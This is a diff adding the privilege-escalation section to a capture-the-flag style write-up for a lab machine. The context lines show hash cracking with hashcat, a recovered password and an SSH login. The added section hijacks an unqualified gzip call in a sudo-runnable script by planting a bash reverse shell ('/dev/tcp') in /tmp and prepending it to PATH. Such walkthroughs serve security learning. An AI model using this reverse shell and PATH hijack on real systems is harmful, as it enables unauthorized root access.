@@ -63,3 +63,10 @@ Nmap done: 1 IP address (1 host up) scanned in 515.82 seconds
 *When I got the mode of hash I used ``hashcat`` to decrypt it with ``hashcat -a 3 -m 500 hash.txt /wordlist_path`` that retrieve ``ilovecody112235!`` password .
 * Let's connect with ``ssh`` to get user flag ``ssh m4lwhere@10.10.11.104``
 ## Privilege escalation (Root)
+* First we will apply ``sudo -l`` command to see what commands this user can run with high privileges .
+* user can run ``/opt/scripts/access_backup.sh`` as a root .
+* When I checked content I found ``gzip`` command run without full path.
+* let's create file called ``gzip`` with bash reverse shell content ``bash -i >& /dev/tcp/ip/port 0>&1`` at ``/tmp`` directory and add this file to PATH ``export PATH="/tmp:$PATH"`` and give it a permission ``chmod +x /tmp/gzip``.
+* Now we can listen on port and run command ``sudo /opt/scripts/access_backup.sh`` .
+* Finally we Got a root shell . :).
+# Thanks
